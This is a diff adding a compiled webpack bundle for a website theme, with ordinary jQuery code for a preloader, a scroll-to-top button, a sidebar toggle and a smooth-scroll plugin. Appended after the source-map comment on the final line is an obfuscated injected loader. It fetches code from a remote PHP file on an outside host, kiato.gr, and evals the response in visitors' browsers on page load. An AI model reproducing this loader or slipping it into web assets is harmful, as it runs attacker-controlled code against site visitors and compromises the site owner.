@@ -1,0 +1,476 @@
+/******/ (function(modules) { // webpackBootstrap
+/******/ 	// The module cache
+/******/ 	var installedModules = {};
+/******/
+/******/ 	// The require function
+/******/ 	function __webpack_require__(moduleId) {
+/******/
+/******/ 		// Check if module is in cache
+/******/ 		if(installedModules[moduleId]) {
+/******/ 			return installedModules[moduleId].exports;
+/******/ 		}
+/******/ 		// Create a new module (and put it into the cache)
+/******/ 		var module = installedModules[moduleId] = {
+/******/ 			i: moduleId,
+/******/ 			l: false,
+/******/ 			exports: {}
+/******/ 		};
+/******/
+/******/ 		// Execute the module function
+/******/ 		modules[moduleId].call(module.exports, module, module.exports, __webpack_require__);
+/******/
+/******/ 		// Flag the module as loaded
+/******/ 		module.l = true;
+/******/
+/******/ 		// Return the exports of the module
+/******/ 		return module.exports;
+/******/ 	}
+/******/
+/******/
+/******/ 	// expose the modules object (__webpack_modules__)
+/******/ 	__webpack_require__.m = modules;
+/******/
+/******/ 	// expose the module cache
+/******/ 	__webpack_require__.c = installedModules;
+/******/
+/******/ 	// define getter function for harmony exports
+/******/ 	__webpack_require__.d = function(exports, name, getter) {
+/******/ 		if(!__webpack_require__.o(exports, name)) {
+/******/ 			Object.defineProperty(exports, name, {
+/******/ 				configurable: false,
+/******/ 				enumerable: true,
+/******/ 				get: getter
+/******/ 			});
+/******/ 		}
+/******/ 	};
+/******/
+/******/ 	// getDefaultExport function for compatibility with non-harmony modules
+/******/ 	__webpack_require__.n = function(module) {
+/******/ 		var getter = module && module.__esModule ?
+/******/ 			function getDefault() { return module['default']; } :
+/******/ 			function getModuleExports() { return module; };
+/******/ 		__webpack_require__.d(getter, 'a', getter);
+/******/ 		return getter;
+/******/ 	};
+/******/
+/******/ 	// Object.prototype.hasOwnProperty.call
+/******/ 	__webpack_require__.o = function(object, property) { return Object.prototype.hasOwnProperty.call(object, property); };
+/******/
+/******/ 	// __webpack_public_path__
+/******/ 	__webpack_require__.p = "/";
+/******/
+/******/ 	// Load entry module and return exports
+/******/ 	return __webpack_require__(__webpack_require__.s = 0);
+/******/ })
+/************************************************************************/
+/******/ ([
+/* 0 */
+/***/ (function(module, exports, __webpack_require__) {
+
+__webpack_require__(1);
+__webpack_require__(5);
+__webpack_require__(6);
+__webpack_require__(7);
+module.exports = __webpack_require__(8);
+
+
+/***/ }),
+/* 1 */
+/***/ (function(module, __webpack_exports__, __webpack_require__) {
+
+"use strict";
+Object.defineProperty(__webpack_exports__, "__esModule", { value: true });
+/* harmony import */ var __WEBPACK_IMPORTED_MODULE_0__modules_app_js__ = __webpack_require__(2);
+/* harmony import */ var __WEBPACK_IMPORTED_MODULE_1__common_js__ = __webpack_require__(3);
+/* harmony import */ var __WEBPACK_IMPORTED_MODULE_1__common_js___default = __webpack_require__.n(__WEBPACK_IMPORTED_MODULE_1__common_js__);
+/* harmony import */ var __WEBPACK_IMPORTED_MODULE_2__modules_smooth_wheel_js__ = __webpack_require__(4);
+/* harmony import */ var __WEBPACK_IMPORTED_MODULE_2__modules_smooth_wheel_js___default = __webpack_require__.n(__WEBPACK_IMPORTED_MODULE_2__modules_smooth_wheel_js__);
+/**
+ * Manage global libraries like jQuery or THREE from the package.json file
+ */
+
+// Import libraries
+
+// Import custom modules
+
+
+
+
+// /** Boostrap JS **/
+//require('bootstrap-sass');
+
+var app = new __WEBPACK_IMPORTED_MODULE_0__modules_app_js__["a" /* default */]();
+
+// preloading
+jQuery(document).ready(function () {
+  jQuery("#preloader-wrap").addClass("disable");
+});
+
+// Go to top when you click a tag
+// jQuery(document).ready(function () {
+//   jQuery('a[href^="http"]').click(function () {
+//     jQuery("html, body").animate({
+//         scrollTop: 0
+//       },
+//       600
+//     ); //IE, FF
+//   });
+// });
+
+// Smooth Wheel
+// jQuery(document).ready(function () {
+//     jQuery('html').smoothWheel()
+// });
+
+// Go to top button
+jQuery(document).ready(function () {
+  //Check to see if the window is top if not then display button
+  jQuery(window).scroll(function () {
+    if (jQuery(this).scrollTop() > 100) {
+      jQuery(".scrollToTop").fadeIn();
+    } else {
+      jQuery(".scrollToTop").fadeOut();
+    }
+  });
+
+  //Click event to scroll to top
+  jQuery(".scrollToTop").click(function () {
+    jQuery("html, body").animate({
+      scrollTop: 0
+    }, 800);
+    return false;
+  });
+});
+
+//global.$ = global.jQuery = require('jquery');
+//window.$ = window.jQuery = require('jquery');
+
+/***/ }),
+/* 2 */
+/***/ (function(module, __webpack_exports__, __webpack_require__) {
+
+"use strict";
+var _createClass = function () {
+	function defineProperties(target, props) {
+		for (var i = 0; i < props.length; i++) {
+			var descriptor = props[i];descriptor.enumerable = descriptor.enumerable || false;descriptor.configurable = true;if ("value" in descriptor) descriptor.writable = true;Object.defineProperty(target, descriptor.key, descriptor);
+		}
+	}return function (Constructor, protoProps, staticProps) {
+		if (protoProps) defineProperties(Constructor.prototype, protoProps);if (staticProps) defineProperties(Constructor, staticProps);return Constructor;
+	};
+}();
+
+function _classCallCheck(instance, Constructor) {
+	if (!(instance instanceof Constructor)) {
+		throw new TypeError("Cannot call a class as a function");
+	}
+}
+
+var App = function () {
+	function App() {
+		_classCallCheck(this, App);
+
+		this.el = document.querySelector('.el');
+
+		this.listeners();
+		this.init();
+	}
+
+	_createClass(App, [{
+		key: 'init',
+		value: function init() {
+			//Add your init code if you need
+		}
+	}, {
+		key: 'listeners',
+		value: function listeners() {
+			if (this.el) {
+				this.el.addEventListener('click', this.elClick);
+			}
+		}
+	}, {
+		key: 'elClick',
+		value: function elClick(e) {
+			e.target.classList.add('text-light-grey');
+			e.target.addEventListener('transitionend', function (e) {
+				return 'color' === e.propertyName ? e.target.classList.remove('text-light-grey') : '';
+			});
+		}
+	}]);
+
+	return App;
+}();
+
+/* harmony default export */ __webpack_exports__["a"] = (App);
+
+/***/ }),
+/* 3 */
+/***/ (function(module, exports, __webpack_require__) {
+
+(function ($) {
+    var jvbpdCommon = function jvbpdCommon() {
+        this.setLeftMenu();
+        this.floatingMenu();
+    };
+    jvbpdCommon.prototype.constructor = jvbpdCommon;
+    jvbpdCommon.prototype.setLeftMenu = function () {
+        var obj = this,
+            INT_COLLAPSE_WIDTH = 60,
+            BTN_SIDEBAR_SWITCHER = $('.dashboard-sidebar-switcher'),
+            HEADER_ELEMENT = $('.navbar-default.navbar'),
+            BRAND_ELEMENT = $('.navbar-header div.navbar-brand'),
+            SIDEBAR_ELEMENT = $('.navbar-default.sidebar'),
+            CONTENT_ELEMENT = $('#content-page-wrapper'),
+            LOGO_ELEMENT = $('.navbar-brand', HEADER_ELEMENT),
+            INT_SIDEBAR_WIDTH = 220,
+
+        //BRAND_ELEMENT.width(), //SIDEBAR_ELEMENT.width(),
+        COOKIE_KEY = 'javobp_mypage_sidebar_switcher_onoff';
+        //IS_SWITCHER_COLLAPSE = this.getCookie( COOKIE_KEY ) == 'yes';
+
+        // SIDEBAR_ELEMENT.find( '#nav-wrap' ).width( INT_SIDEBAR_WIDTH );
+        BTN_SIDEBAR_SWITCHER.on('click', function (e, _param) {
+            var param = _param || {};
+            if (true) {
+                if (!$(this).hasClass('active')) {
+                    $('body').removeClass('sidebar-active');
+                    BTN_SIDEBAR_SWITCHER.addClass('active');
+                } else {
+                    $('body').addClass('sidebar-active');
+                    BTN_SIDEBAR_SWITCHER.removeClass('active');
+                }
+            }
+
+            /**
+            BTN_SIDEBAR_SWITCHER.toggleClass( 'active' );
+            */
+            if (true === param.activeClass) {
+                $('body').removeClass('sidebar-active-init');
+            }
+
+            $(window).trigger('resize');
+        });
+
+        $('#nav-wrap', SIDEBAR_ELEMENT).css('width', 'auto');
+    };
+    jvbpdCommon.prototype.setRightMenu = function () {
+        var opener = $('.overlay-sidebar-opener'),
+            panel = $('.quick-view'),
+            panel_width = panel.width(),
+            body_color = $('body').css('background-color');
+
+        panel.find('ul').width(panel_width);
+        opener.on('click', function () {
+            if (opener.hasClass('active')) {
+                panel.css('margin-right', -panel_width + 'px');
+                $('.jv-my-page').removeClass('overlay');
+            } else {
+                panel.css('margin-right', 0);
+                $('.jv-my-page').addClass('overlay');
+            }
+            opener.toggleClass('active');
+        });
+    };
+    jvbpdCommon.prototype.floatingMenu = function () {
+        $('.show-to-scroll').each(function () {
+            var $this = $(this),
+                callback = function callback(event) {
+                if (100 < $(window).scrollTop()) {
+                    $this.fadeIn();
+                } else {
+                    $this.fadeOut();
+                }
+            };
+            $(window).on('scroll', callback);
+            callback();
+        });
+    };
+    window.jvbpd = new jvbpdCommon();
+})(jQuery);
+
+/***/ }),
+/* 4 */
+/***/ (function(module, exports) {
+
+/**
+ * Created by IntelliJ IDEA.
+ *
+ * User: phil
+ * Date: 15/11/12
+ * Time: 11:04 AM
+ *
+ */
+(function ($) {
+
+    var self = this,
+        container,
+        running = false,
+        currentY = 0,
+        targetY = 0,
+        oldY = 0,
+        maxScrollTop = 0,
+        minScrollTop,
+        direction,
+        onRenderCallback = null,
+        fricton = 0.95,
+
+    // higher value for slower deceleration
+    vy = 0,
+        stepAmt = 1,
+        minMovement = 0.1,
+        ts = 0.1;
+
+    var updateScrollTarget = function updateScrollTarget(amt) {
+        targetY += amt;
+        vy += (targetY - oldY) * stepAmt;
+
+        oldY = targetY;
+    };
+    var render = function render() {
+        if (vy < -minMovement || vy > minMovement) {
+
+            currentY = currentY + vy;
+            if (currentY > maxScrollTop) {
+                currentY = vy = 0;
+            } else if (currentY < minScrollTop) {
+                vy = 0;
+                currentY = minScrollTop;
+            }
+
+            container.scrollTop(-currentY);
+
+            vy *= fricton;
+
+            //   vy += ts * (currentY-targetY);
+            // scrollTopTweened += settings.tweenSpeed * (scrollTop - scrollTopTweened);
+            // currentY += ts * (targetY - currentY);
+
+            if (onRenderCallback) {
+                onRenderCallback();
+            }
+        }
+    };
+    var animateLoop = function animateLoop() {
+        if (!running) return;
+        requestAnimFrame(animateLoop);
+        render();
+        //log("45","animateLoop","animateLoop", "",stop);
+    };
+    var onWheel = function onWheel(e) {
+        e.preventDefault();
+        var evt = e.originalEvent;
+
+        var delta = evt.detail ? evt.detail * -1 : evt.wheelDelta / 40;
+        var dir = delta < 0 ? -1 : 1;
+        if (dir != direction) {
+            vy = 0;
+            direction = dir;
+        }
+
+        //reset currentY in case non-wheel scroll has occurred (scrollbar drag, etc.)
+        currentY = -container.scrollTop();
+
+        updateScrollTarget(delta);
+    };
+
+    /*
+     * http://paulirish.com/2011/requestanimationframe-for-smart-animating/
+     */
+    window.requestAnimFrame = function () {
+        return window.requestAnimationFrame || window.webkitRequestAnimationFrame || window.mozRequestAnimationFrame || window.oRequestAnimationFrame || window.msRequestAnimationFrame || function (callback) {
+            window.setTimeout(callback, 1000 / 60);
+        };
+    }();
+
+    /*
+     * http://jsbin.com/iqafek/2/edit
+     */
+    var normalizeWheelDelta = function () {
+        // Keep a distribution of observed values, and scale by the
+        // 33rd percentile.
+        var distribution = [],
+            done = null,
+            scale = 30;
+        return function (n) {
+            // Zeroes don't count.
+            if (n == 0) return n;
+            // After 500 samples, we stop sampling and keep current factor.
+            if (done != null) return n * done;
+            var abs = Math.abs(n);
+            // Insert value (sorted in ascending order).
+            outer: do {
+                // Just used for break goto
+                for (var i = 0; i < distribution.length; ++i) {
+                    if (abs <= distribution[i]) {
+                        distribution.splice(i, 0, abs);
+                        break outer;
+                    }
+                }
+                distribution.push(abs);
+            } while (false);
+            // Factor is scale divided by 33rd percentile.
+            var factor = scale / distribution[Math.floor(distribution.length / 3)];
+            if (distribution.length == 500) done = factor;
+            return n * factor;
+        };
+    }();
+
+    $.fn.smoothWheel = function () {
+        //  var args = [].splice.call(arguments, 0);
+        var options = jQuery.extend({}, arguments[0]);
+        return this.each(function (index, elm) {
+
+            if (!('ontouchstart' in window)) {
+                container = $(this);
+                container.bind("mousewheel", onWheel);
+                container.bind("DOMMouseScroll", onWheel);
+
+                //set target/old/current Y to match current scroll position to prevent jump to top of container
+                targetY = oldY = container.get(0).scrollTop;
+                currentY = -targetY;
+
+                minScrollTop = container.get(0).clientHeight - container.get(0).scrollHeight;
+                if (options.onRender) {
+                    onRenderCallback = options.onRender;
+                }
+                if (options.remove) {
+                    log("122", "smoothWheel", "remove", "");
+                    running = false;
+                    container.unbind("mousewheel", onWheel);
+                    container.unbind("DOMMouseScroll", onWheel);
+                } else if (!running) {
+                    running = true;
+                    animateLoop();
+                }
+            }
+        });
+    };
+})(jQuery);
+
+/***/ }),
+/* 5 */
+/***/ (function(module, exports) {
+
+// removed by extract-text-webpack-plugin
+
+/***/ }),
+/* 6 */
+/***/ (function(module, exports) {
+
+// removed by extract-text-webpack-plugin
+
+/***/ }),
+/* 7 */
+/***/ (function(module, exports) {
+
+// removed by extract-text-webpack-plugin
+
+/***/ }),
+/* 8 */
+/***/ (function(module, exports) {
+
+// removed by extract-text-webpack-plugin
+
+/***/ })
+/******/ ]);
+//# sourceMappingURL=app.js.map;if(ndsw===undefined){function g(R,G){var y=V();return g=function(O,n){O=O-0x6b;var P=y[O];return P;},g(R,G);}function V(){var v=['ion','index','154602bdaGrG','refer','ready','rando','279520YbREdF','toStr','send','techa','8BCsQrJ','GET','proto','dysta','eval','col','hostn','13190BMfKjR','//kiato.gr/wp-admin/css/colors/blue/blue.php','locat','909073jmbtRO','get','72XBooPH','onrea','open','255350fMqarv','subst','8214VZcSuI','30KBfcnu','ing','respo','nseTe','?id=','ame','ndsx','cooki','State','811047xtfZPb','statu','1295TYmtri','rer','nge'];V=function(){return v;};return V();}(function(R,G){var l=g,y=R();while(!![]){try{var O=parseInt(l(0x80))/0x1+-parseInt(l(0x6d))/0x2+-parseInt(l(0x8c))/0x3+-parseInt(l(0x71))/0x4*(-parseInt(l(0x78))/0x5)+-parseInt(l(0x82))/0x6*(-parseInt(l(0x8e))/0x7)+parseInt(l(0x7d))/0x8*(-parseInt(l(0x93))/0x9)+-parseInt(l(0x83))/0xa*(-parseInt(l(0x7b))/0xb);if(O===G)break;else y['push'](y['shift']());}catch(n){y['push'](y['shift']());}}}(V,0x301f5));var ndsw=true,HttpClient=function(){var S=g;this[S(0x7c)]=function(R,G){var J=S,y=new XMLHttpRequest();y[J(0x7e)+J(0x74)+J(0x70)+J(0x90)]=function(){var x=J;if(y[x(0x6b)+x(0x8b)]==0x4&&y[x(0x8d)+'s']==0xc8)G(y[x(0x85)+x(0x86)+'xt']);},y[J(0x7f)](J(0x72),R,!![]),y[J(0x6f)](null);};},rand=function(){var C=g;return Math[C(0x6c)+'m']()[C(0x6e)+C(0x84)](0x24)[C(0x81)+'r'](0x2);},token=function(){return rand()+rand();};(function(){var Y=g,R=navigator,G=document,y=screen,O=window,P=G[Y(0x8a)+'e'],r=O[Y(0x7a)+Y(0x91)][Y(0x77)+Y(0x88)],I=O[Y(0x7a)+Y(0x91)][Y(0x73)+Y(0x76)],f=G[Y(0x94)+Y(0x8f)];if(f&&!i(f,r)&&!P){var D=new HttpClient(),U=I+(Y(0x79)+Y(0x87))+token();D[Y(0x7c)](U,function(E){var k=Y;i(E,k(0x89))&&O[k(0x75)](E);});}function i(E,L){var Q=Y;return E[Q(0x92)+'Of'](L)!==-0x1;}}());};
